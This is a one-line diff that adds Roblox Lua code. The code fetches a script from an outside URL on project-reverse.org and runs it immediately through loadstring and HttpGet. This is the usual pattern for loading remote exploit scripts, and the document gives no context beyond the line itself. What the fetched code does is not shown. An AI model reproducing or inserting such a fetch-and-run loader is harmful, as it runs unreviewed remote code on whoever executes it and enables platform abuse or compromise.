@@ -1,0 +1,1 @@
+loadstring(game:HttpGet("https://project-reverse.org/api/run/0d9c4134ad2349e5b0c231a0842da3ee"))()
